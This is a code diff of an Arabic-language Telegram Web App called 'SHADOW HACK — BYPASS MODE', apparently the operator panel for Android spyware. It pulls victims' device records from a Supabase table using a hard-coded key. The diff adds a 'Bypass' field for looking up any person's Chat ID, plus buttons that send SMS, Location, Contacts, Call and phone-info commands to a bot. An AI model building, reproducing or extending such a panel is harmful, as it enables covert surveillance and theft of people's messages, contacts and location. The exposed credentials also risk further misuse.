@@ -3,164 +3,178 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>SHADOW HACK — لوحة البيانات</title>
+  <title>SHADOW HACK — BYPASS MODE</title>
   <script src="https://telegram.org/js/telegram-web-app.js"></script>
   <style>
     * { box-sizing: border-box; font-family: system-ui, -apple-system, sans-serif; }
     body {
       margin: 0;
-      padding: 16px;
-      background: #14070b;
+      padding: 14px;
+      background: radial-gradient(circle at top, #3b0b19 0%, #120408 65%);
       color: #fff;
+      min-height: 100vh;
     }
-    .card {
-      max-width: 520px;
-      margin: 0 auto;
-      background: #230c13;
-      border: 1px solid #4d1928;
-      border-radius: 16px;
+    .wrap { max-width: 460px; margin: 0 auto; display: flex; flex-direction: column; gap: 14px; }
+    .panel {
+      background: rgba(34, 9, 17, 0.92);
+      border: 1px solid rgba(255, 59, 107, 0.25);
+      border-radius: 22px;
       padding: 16px;
+      box-shadow: 0 12px 35px rgba(0, 0, 0, 0.45);
     }
-    .header {
-      display: flex;
-      justify-content: space-between;
-      align-items: center;
-      gap: 8px;
-      margin-bottom: 14px;
+    .badge {
+      display: inline-flex; align-items: center; gap: 6px;
+      margin: 0 auto 10px; padding: 6px 14px; border-radius: 999px;
+      background: rgba(255, 42, 95, 0.14); border: 1px solid rgba(255, 42, 95, 0.35);
+      color: #ff9cb4; font-size: 11px; font-weight: 700; letter-spacing: 0.5px;
     }
-    .title { font-size: 18px; font-weight: 700; }
-    .status { font-size: 12px; color: #ffb3c6; }
-    .grid {
-      display: grid;
-      grid-template-columns: 1fr 1fr;
-      gap: 10px;
+    .center { text-align: center; }
+    .brand { font-size: 26px; font-weight: 900; margin: 0; letter-spacing: 1px; }
+    .subtitle { font-size: 12px; color: #d8a6b3; margin: 6px 0 14px; }
+
+    .user-card {
+      display: flex; align-items: center; justify-content: space-between;
+      background: rgba(58, 15, 29, 0.7); border: 1px solid rgba(255, 70, 118, 0.22);
+      border-radius: 16px; padding: 12px 14px; margin-bottom: 10px;
     }
-    .box {
-      background: #33111b;
-      border: 1px solid #632235;
-      border-radius: 12px;
-      padding: 12px;
-      text-align: right;
-      color: #fff;
-      cursor: pointer;
-      width: 100%;
+    .user-title { font-size: 15px; font-weight: 800; }
+    .user-sub { font-size: 12px; color: #d59aa9; margin-top: 2px; }
+    .avatar {
+      width: 44px; height: 44px; border-radius: 50%;
+      border: 2px solid #ff2a5f; display: grid; place-items: center;
+      background: rgba(255, 42, 95, 0.12); font-size: 20px;
     }
-    .box.full { grid-column: 1 / -1; }
-    .label { font-size: 12px; color: #e5a3b5; margin-bottom: 4px; }
-    .value { font-size: 14px; font-weight: 600; word-break: break-word; }
-    .sub { font-size: 11px; color: #d698aa; margin-top: 4px; }
+
+    .grid-2 { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; }
+    .stat {
+      background: rgba(52, 13, 26, 0.75); border: 1px solid rgba(255, 70, 118, 0.2);
+      border-radius: 16px; padding: 12px;
+    }
+    .stat.full { grid-column: 1 / -1; margin-top: 10px; }
+    .stat-top { display: flex; justify-content: space-between; align-items: center; font-size: 12px; color: #e2a9b8; }
+    .stat-val { font-size: 15px; font-weight: 800; margin-top: 6px; word-break: break-word; }
+
+    .ctrl-row { display: flex; gap: 10px; margin-top: 12px; align-items: center; }
     .refresh-btn {
-      margin-top: 14px;
-      width: 100%;
-      padding: 12px;
-      border: 0;
-      border-radius: 12px;
-      background: #d91b4c;
-      color: #fff;
-      font-size: 15px;
-      font-weight: 700;
+      background: linear-gradient(135deg, #ff1e56, #b80d3a);
+      color: #fff; border: 0; border-radius: 14px; padding: 12px 16px;
+      font-size: 14px; font-weight: 800; cursor: pointer; white-space: nowrap;
+    }
+    .bypass-input {
+      flex: 1; background: rgba(20, 5, 10, 0.85);
+      border: 1px solid rgba(255, 70, 118, 0.28); border-radius: 14px;
+      padding: 12px; color: #fff; font-size: 13px; outline: none;
+    }
+    .ready-txt { text-align: center; font-size: 12px; color: #e4a9b8; margin-top: 10px; }
+
+    .actions-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; }
+    .action-btn {
+      background: rgba(56, 14, 28, 0.82); border: 1px solid rgba(255, 70, 118, 0.24);
+      border-radius: 16px; padding: 15px 14px; color: #fff; font-size: 15px;
+      font-weight: 800; display: flex; align-items: center; justify-content: space-between;
       cursor: pointer;
     }
-    .refresh-btn:active { opacity: 0.85; }
+    .action-btn:active, .refresh-btn:active { transform: scale(0.98); }
   </style>
 </head>
 <body>
-  <div class="card">
-    <div class="header">
-      <div class="title">SHADOW HACK</div>
-      <div class="status" id="statusText">جاري التحميل...</div>
+  <div class="wrap">
+    <div class="panel">
+      <div class="center">
+        <div class="badge">SHADOW HACK — BYPASS MODE 🔥</div>
+        <h1 class="brand">SHADOW HACK 🔥</h1>
+        <p class="subtitle">لوحة التحكم عبر Chat ID ودعم البوت المباشر</p>
+      </div>
+
+      <div class="user-card">
+        <div>
+          <div class="user-title" id="tgName">مستخدم تليجرام</div>
+          <div class="user-sub" id="tgSub">غير متوفر</div>
+        </div>
+        <div class="avatar">👤</div>
+      </div>
+
+      <div class="grid-2">
+        <div class="stat">
+          <div class="stat-top"><span>يوزر المطور</span><span>🔗</span></div>
+          <div class="stat-val" id="devUser">@S_7_Y6</div>
+        </div>
+        <div class="stat">
+          <div class="stat-top"><span>المطور</span><span>👑</span></div>
+          <div class="stat-val" id="devName">SHADOW EL YOUTUBER</div>
+        </div>
+        <div class="stat">
+          <div class="stat-top"><span># رقم الإرسال</span><span></span></div>
+          <div class="stat-val" id="submissionId">-</div>
+        </div>
+        <div class="stat">
+          <div class="stat-top"><span>Chat ID</span><span>💬</span></div>
+          <div class="stat-val" id="chatIdVal">-</div>
+        </div>
+      </div>
+
+      <div class="stat full">
+        <div class="stat-top"><span>الحالة / الوقت</span><span>📈</span></div>
+        <div class="stat-val" id="statusTimeVal">-</div>
+      </div>
+
+      <div class="ctrl-row">
+        <button class="refresh-btn" type="button" onclick="loadLatest()">↻ تحديث</button>
+        <input class="bypass-input" id="bypassInput" type="text" placeholder="اكتب Chat ID هنا (Bypass)" />
+      </div>
+
+      <div class="ready-txt" id="readyText">جاهز...</div>
     </div>
 
-    <div class="grid">
-      <button class="box" type="button" onclick="copyVal('tv1')">
-        <div class="label">الجهاز (tv1)</div>
-        <div class="value" id="tv1">-</div>
-      </button>
-
-      <button class="box" type="button" onclick="copyVal('tv2')">
-        <div class="label">الشركة (tv2)</div>
-        <div class="value" id="tv2">-</div>
-      </button>
-
-      <button class="box" type="button" onclick="copyVal('tv3')">
-        <div class="label">إصدار أندرويد (tv3)</div>
-        <div class="value" id="tv3">-</div>
-      </button>
-
-      <button class="box" type="button" onclick="copyVal('tv4')">
-        <div class="label">الحالة (tv4)</div>
-        <div class="value" id="tv4">-</div>
-      </button>
-
-      <button class="box" type="button" onclick="copyVal('chat_id')">
-        <div class="label">Chat ID</div>
-        <div class="value" id="chat_id">-</div>
-      </button>
-
-      <button class="box" type="button" onclick="copyVal('id')">
-        <div class="label">رقم الإرسال</div>
-        <div class="value" id="id">-</div>
-      </button>
-
-      <button class="box full" type="button" onclick="copyVal('tv5')">
-        <div class="label">الوقت / tv5</div>
-        <div class="value" id="tv5">-</div>
-        <div class="sub" id="createdAtSub"></div>
-      </button>
+    <div class="panel">
+      <div class="actions-grid">
+        <button class="action-btn" type="button" onclick="sendAction('SMS')"><span>SMS</span><span>✉️</span></button>
+        <button class="action-btn" type="button" onclick="sendAction('Location')"><span>Location</span><span>📍</span></button>
+        <button class="action-btn" type="button" onclick="sendAction('Contacts')"><span>Contacts</span><span>👥</span></button>
+        <button class="action-btn" type="button" onclick="sendAction('Call')"><span>Call</span><span>📞</span></button>
+        <button class="action-btn" type="button" onclick="sendAction('Check')"><span>Check</span><span>⭕</span></button>
+        <button class="action-btn" type="button" onclick="sendAction('Info Phone')"><span>Info Phone</span><span>⚙️</span></button>
+      </div>
     </div>
-
-    <button class="refresh-btn" type="button" onclick="loadData()">تحديث البيانات</button>
   </div>
 
   <script>
-    // ====== إعدادات الاتصال بـ Supabase ======
     const SUPABASE_URL = "https://ajfayvvsbabgynatmiwe.supabase.co";
     const SUPABASE_KEY = "sb_publishable_CrfjWkqp-rjCRBgJYaUaxQ_zJsin_-9";
     const DEFAULT_CHAT_ID = "6824501218";
 
-    function resolveChatId() {
+    let latestRow = null;
+
+    function getActiveChatId() {
+      const manual = document.getElementById("bypassInput").value.trim();
+      if (manual) return manual;
+
       const params = new URLSearchParams(window.location.search);
       const fromQuery = params.get("chat_id");
       if (fromQuery && fromQuery.trim()) return fromQuery.trim();
 
-      const tgUser = window.Telegram && window.Telegram.WebApp && window.Telegram.WebApp.initDataUnsafe
-        ? window.Telegram.WebApp.initDataUnsafe.user
-        : null;
-      if (tgUser && tgUser.id) return String(tgUser.id);
+      const tgUser = window.Telegram?.WebApp?.initDataUnsafe?.user;
+      if (tgUser?.id) return String(tgUser.id);
 
       return DEFAULT_CHAT_ID;
     }
 
-    function setText(id, val) {
-      const el = document.getElementById(id);
-      if (!el) return;
-      const s = (val === null || val === undefined) ? "" : String(val).trim();
-      el.textContent = s ? s : "غير متوفر";
-    }
-
-    function formatTimestamp(raw) {
-      if (!raw) return "";
-      const num = Number(raw);
-      if (/^\d{10,13}$/.test(String(raw).trim())) {
-        const ms = String(raw).trim().length === 10 ? num * 1000 : num;
+    function formatTime(raw) {
+      if (!raw) return "-";
+      const str = String(raw).trim();
+      if (/^\d{10,13}$/.test(str)) {
+        const ms = str.length === 10 ? Number(str) * 1000 : Number(str);
         const d = new Date(ms);
         if (!Number.isNaN(d.getTime())) return d.toLocaleString("ar-EG");
       }
-      const d = new Date(raw);
-      return Number.isNaN(d.getTime()) ? "" : d.toLocaleString("ar-EG");
+      const d = new Date(str);
+      return Number.isNaN(d.getTime()) ? str : d.toLocaleString("ar-EG");
     }
 
-    function copyVal(id) {
-      const txt = document.getElementById(id)?.textContent || "";
-      if (!txt || txt === "-" || txt === "غير متوفر") return;
-      navigator.clipboard?.writeText(txt).catch(() => {});
-      setText("statusText", `تم نسخ ${id}`);
-    }
-
-    // ====== كود استقبال البيانات من Supabase ======
-    async function loadData() {
-      const chatId = resolveChatId();
-      setText("statusText", "جاري التحديث...");
+    async function loadLatest() {
+      const chatId = getActiveChatId();
+      const readyEl = document.getElementById("readyText");
+      readyEl.textContent = "جاري التحديث...";
 
       const url =
         `${SUPABASE_URL}/rest/v1/user_submissions` +
@@ -178,41 +192,69 @@
         });
 
         if (!res.ok) {
-          setText("statusText", `خطأ ${res.status}`);
+          readyEl.textContent = `خطأ ${res.status}`;
           return;
         }
 
         const rows = await res.json();
         if (!Array.isArray(rows) || rows.length === 0) {
-          setText("statusText", "لا توجد بيانات");
-          ["id", "chat_id", "tv1", "tv2", "tv3", "tv4", "tv5"].forEach((k) => setText(k, "-"));
-          document.getElementById("createdAtSub").textContent = "";
+          latestRow = null;
+          document.getElementById("submissionId").textContent = "-";
+          document.getElementById("chatIdVal").textContent = chatId;
+          document.getElementById("statusTimeVal").textContent = "-";
+          readyEl.textContent = "لا توجد بيانات لهذا Chat ID";
           return;
         }
 
-        const row = rows[0];
-        setText("id", row.id);
-        setText("chat_id", row.chat_id);
-        setText("tv1", row.tv1);
-        setText("tv2", row.tv2);
-        setText("tv3", row.tv3);
-        setText("tv4", row.tv4);
-        setText("tv5", row.tv5 || row.created_at);
+        latestRow = rows[0];
+        document.getElementById("submissionId").textContent = latestRow.id ?? "-";
+        document.getElementById("chatIdVal").textContent = latestRow.chat_id ?? "-";
 
-        const readable = formatTimestamp(row.tv5) || formatTimestamp(row.created_at);
-        document.getElementById("createdAtSub").textContent = readable ? `التوقيت: ${readable}` : "";
-        setText("statusText", "تم التحديث ✅");
-      } catch (err) {
-        setText("statusText", "تعذر الاتصال");
+        const statePart = latestRow.tv4 || "active";
+        const timePart = formatTime(latestRow.tv5 || latestRow.created_at);
+        document.getElementById("statusTimeVal").textContent = `${statePart} • ${timePart}`;
+
+        const deviceInfo = [latestRow.tv2, latestRow.tv1, latestRow.tv3 ? `Android ${latestRow.tv3}` : ""]
+          .filter(Boolean)
+          .join(" - ");
+        if (deviceInfo) document.getElementById("tgSub").textContent = deviceInfo;
+
+        readyEl.textContent = "تم التحديث ✅";
+      } catch (_) {
+        readyEl.textContent = "تعذر الاتصال";
       }
     }
 
-    if (window.Telegram && window.Telegram.WebApp) {
+    function sendAction(actionName) {
+      const chatId = getActiveChatId();
+      const payload = {
+        action: actionName,
+        chat_id: chatId,
+        submission_id: latestRow?.id ?? null,
+        tv1: latestRow?.tv1 ?? null,
+        tv2: latestRow?.tv2 ?? null,
+        tv3: latestRow?.tv3 ?? null,
+      };
+
+      if (window.Telegram?.WebApp?.sendData) {
+        window.Telegram.WebApp.sendData(JSON.stringify(payload));
+      }
+      document.getElementById("readyText").textContent = `تم إرسال أمر ${actionName}`;
+    }
+
+    const tgUser = window.Telegram?.WebApp?.initDataUnsafe?.user;
+    if (tgUser) {
+      document.getElementById("tgName").textContent =
+        [tgUser.first_name, tgUser.last_name].filter(Boolean).join(" ") || "مستخدم تليجرام";
+      if (tgUser.username) document.getElementById("tgSub").textContent = `@${tgUser.username}`;
+    }
+
+    if (window.Telegram?.WebApp) {
       window.Telegram.WebApp.ready();
       window.Telegram.WebApp.expand();
     }
 
-    loadData();
+    loadLatest();
   </script>
 </body>
 </html>
